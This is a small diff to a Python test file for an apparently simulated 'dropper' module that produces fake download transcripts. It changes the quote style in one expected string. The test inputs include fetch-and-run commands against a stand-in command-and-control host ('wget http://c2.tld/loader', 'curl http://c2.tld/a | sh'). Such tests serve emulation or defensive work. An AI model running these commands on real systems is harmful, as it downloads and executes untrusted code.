@@ -80,7 +80,7 @@ class TestTranscript:
 
     def test_the_saved_name_appears(self):
         text = dropper.transcript(dropper.parse("wget http://c2.tld/loader"), 4096)
-        assert "'loader' saved" in text
+        assert "‘loader’ saved" in text
 
     def test_curl_is_silent_when_streaming(self):
         assert dropper.transcript(dropper.parse("curl http://c2.tld/a | sh"), 900) == ""
